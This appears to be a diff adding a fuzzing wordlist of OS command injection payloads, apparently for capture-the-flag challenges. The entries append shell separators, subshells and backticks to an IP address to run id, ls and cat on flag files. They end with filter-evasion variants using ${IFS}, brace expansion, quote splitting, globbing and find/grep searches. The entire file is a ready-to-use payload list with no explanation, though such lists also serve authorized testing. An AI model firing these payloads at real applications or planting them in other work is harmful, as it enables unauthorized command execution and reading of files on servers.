@@ -1,0 +1,130 @@
+127.0.0.1; id
+; id
+'; id #
+"; id #
+127.0.0.1| id
+| id
+'| id #
+"| id #
+127.0.0.1|| id
+|| id
+'|| id #
+"|| id #
+127.0.0.1& id
+& id
+'& id #
+"& id #
+127.0.0.1&& id
+&& id
+'&& id #
+"&& id #
+$(id)
+`id`
+127.0.0.1$(id)
+127.0.0.1; ls
+; ls
+'; ls #
+"; ls #
+127.0.0.1| ls
+| ls
+'| ls #
+"| ls #
+127.0.0.1|| ls
+|| ls
+'|| ls #
+"|| ls #
+127.0.0.1& ls
+& ls
+'& ls #
+"& ls #
+127.0.0.1&& ls
+&& ls
+'&& ls #
+"&& ls #
+$(ls)
+`ls`
+127.0.0.1$(ls)
+127.0.0.1; ls /
+; ls /
+'; ls / #
+"; ls / #
+127.0.0.1| ls /
+| ls /
+'| ls / #
+"| ls / #
+127.0.0.1|| ls /
+|| ls /
+'|| ls / #
+"|| ls / #
+127.0.0.1& ls /
+& ls /
+'& ls / #
+"& ls / #
+127.0.0.1&& ls /
+&& ls /
+'&& ls / #
+"&& ls / #
+$(ls /)
+`ls /`
+127.0.0.1$(ls /)
+127.0.0.1; cat flag.txt
+; cat flag.txt
+'; cat flag.txt #
+"; cat flag.txt #
+127.0.0.1| cat flag.txt
+| cat flag.txt
+'| cat flag.txt #
+"| cat flag.txt #
+127.0.0.1|| cat flag.txt
+|| cat flag.txt
+'|| cat flag.txt #
+"|| cat flag.txt #
+127.0.0.1& cat flag.txt
+& cat flag.txt
+'& cat flag.txt #
+"& cat flag.txt #
+127.0.0.1&& cat flag.txt
+&& cat flag.txt
+'&& cat flag.txt #
+"&& cat flag.txt #
+$(cat flag.txt)
+`cat flag.txt`
+127.0.0.1$(cat flag.txt)
+127.0.0.1; cat /flag.txt
+; cat /flag.txt
+'; cat /flag.txt #
+"; cat /flag.txt #
+127.0.0.1| cat /flag.txt
+| cat /flag.txt
+'| cat /flag.txt #
+"| cat /flag.txt #
+127.0.0.1|| cat /flag.txt
+|| cat /flag.txt
+'|| cat /flag.txt #
+"|| cat /flag.txt #
+127.0.0.1& cat /flag.txt
+& cat /flag.txt
+'& cat /flag.txt #
+"& cat /flag.txt #
+127.0.0.1&& cat /flag.txt
+&& cat /flag.txt
+'&& cat /flag.txt #
+"&& cat /flag.txt #
+$(cat /flag.txt)
+`cat /flag.txt`
+127.0.0.1$(cat /flag.txt)
+127.0.0.1;ls${IFS}/
+127.0.0.1;cat${IFS}flag.txt
+127.0.0.1;cat${IFS}/flag.txt
+127.0.0.1;cat</flag.txt
+127.0.0.1;cat<flag.txt
+127.0.0.1;{cat,flag.txt}
+127.0.0.1;c'a't flag.txt
+127.0.0.1;c\at flag.txt
+127.0.0.1;tac flag.txt
+127.0.0.1;head flag.txt
+127.0.0.1;cat fl*
+127.0.0.1;cat /fl*
+127.0.0.1;cat f?ag.txt
+127.0.0.1;find / -name '*flag*'
+127.0.0.1;grep -r flag .
